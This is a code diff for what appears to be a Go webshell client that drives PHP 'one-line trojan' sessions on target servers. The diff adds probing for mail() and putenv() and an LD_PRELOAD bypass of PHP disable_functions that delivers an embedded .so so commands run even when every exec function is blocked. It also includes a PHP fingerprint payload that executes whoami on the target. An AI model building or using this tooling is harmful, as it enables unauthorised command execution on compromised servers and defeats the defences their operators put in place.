@@ -53,6 +53,13 @@ type ProbeInfo struct {
 	Platform    string   `json:"platform"`            // linux | windows
 	SafeMode    bool     `json:"safe_mode,omitempty"` // PHP safe_mode=1（exec 不能带 2>&1）
 	ExecBlocked bool     `json:"exec_blocked,omitempty"`
+	// disable_functions 绕过（移植自 ARTEX 0.4.8）：exec 系全禁 + mail()/putenv()
+	// 可用时投递内嵌 .so 探活；Bypass="ld_preload" 表示构造器确实执行过。
+	Mail       bool   `json:"mail,omitempty"`
+	Putenv     bool   `json:"putenv,omitempty"`
+	Bypass     string `json:"bypass,omitempty"`
+	BypassLib  string `json:"bypass_lib,omitempty"`
+	BypassNote string `json:"bypass_note,omitempty"`
 }
 
 // HTTPShell 是一句话马会话。零值不可用，经 Probe / NewHTTPShell 构造。
@@ -77,6 +84,10 @@ type HTTPShell struct {
 	targetOS    string
 	safeMode    bool
 	execBlocked bool
+	mailOK      bool
+	putenvOK    bool
+	bypass      string // 已确认可用的绕过：ld_preload
+	bypassLib   string // 投递到目标侧的 .so 路径
 
 	mu    sync.RWMutex
 	funcs []string // php 可用执行函数（探测记忆）
@@ -555,6 +566,17 @@ func (s *HTTPShell) probe(ctx context.Context) (ProbeInfo, error) {
 		info.ExecBlocked = !caps.execRan
 		s.execBlocked = !caps.execRan
 		s.SetFuncs(caps.funcs)
+		info.Mail, info.Putenv = caps.mail, caps.putenv
+		s.mailOK, s.putenvOK = caps.mail, caps.putenv
+		// exec 系全禁时，唯一还能跑命令的路是内建 LD_PRELOAD 绕过。
+		// 前提（mail()+putenv()）不满足就如实写进 BypassNote，不伪造可用。
+		if len(caps.funcs) == 0 {
+			if caps.mail && caps.putenv {
+				s.probeBypass(ctx, &info)
+			} else {
+				info.BypassNote = "mail()/putenv() 不全可用，LD_PRELOAD 绕过前提不满足"
+			}
+		}
 		return info, nil
 	case "phpcmd":
 		if err := s.probeEcho(ctx, "linux"); err != nil {
@@ -601,6 +623,8 @@ func (s *HTTPShell) probeEcho(ctx context.Context, platform string) error {
 // phpCaps 是 PHP eval 马的能力指纹：可用执行函数 + safe_mode。
 type phpCaps struct {
 	funcs    []string
+	mail     bool
+	putenv   bool
 	safeMode bool
 	execRan  bool // @exec("whoami") 是否真的拿得到 stdout
 }
@@ -612,6 +636,8 @@ func (s *HTTPShell) probePHPCaps(ctx context.Context) (phpCaps, error) {
 	payload := `echo "` + m.start + `";` +
 		`foreach(array("exec","shell_exec","system","passthru") as $f){if(function_exists($f)){echo $f.",";}}` +
 		`if(function_exists("ini_get")&&@ini_get("safe_mode")){echo "SAFEMODE,";}` +
+		`if(function_exists("mail")){echo "MAILOK,";}` +
+		`if(function_exists("putenv")){echo "PUTENVOK,";}` +
 		`@exec("whoami",$e);if(implode("",$e)!==""){echo "EXECRUN,";}` +
 		`echo "` + m.end + `";`
 	body, err := s.post(ctx, url.Values{s.password: {payload}}, 0)
@@ -632,6 +658,8 @@ func (s *HTTPShell) probePHPCaps(ctx context.Context) (phpCaps, error) {
 		}
 	}
 	caps.safeMode = have["SAFEMODE"]
+	caps.mail = have["MAILOK"]
+	caps.putenv = have["PUTENVOK"]
 	caps.execRan = have["EXECRUN"]
 	return caps, nil
 }
